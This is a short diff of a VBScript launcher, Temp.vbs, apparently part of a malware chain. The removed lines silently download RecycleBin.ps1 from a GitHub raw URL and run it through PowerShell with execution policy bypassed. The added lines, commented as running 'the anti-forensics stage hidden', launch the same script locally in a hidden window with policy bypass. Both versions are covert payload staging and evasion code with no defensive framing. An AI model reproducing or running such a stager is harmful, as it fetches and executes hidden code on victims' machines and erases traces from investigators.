@@ -1,4 +1,4 @@
-Set objShell = CreateObject("WScript.Shell")
-objShell.Run "powershell.exe -Command Invoke-WebRequest -Uri https://raw.githubusercontent.com/loneprose02/--/refs/heads/main/RecycleBin.ps1 -OutFile C:\RecycleBin.ps1", 0, True
-objShell.Run "powershell.exe -ExecutionPolicy Bypass -File C:\RecycleBin.ps1", 0, True
-objShell.Run "powershell.exe exit", 0, False
+' Temp.vbs - runs the anti-forensics stage hidden
+Set sh = CreateObject("WScript.Shell")
+base = CreateObject("Scripting.FileSystemObject").GetParentFolderName(WScript.ScriptFullName)
+sh.Run "powershell.exe -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -File """ & base & "\RecycleBin.ps1""", 0, False
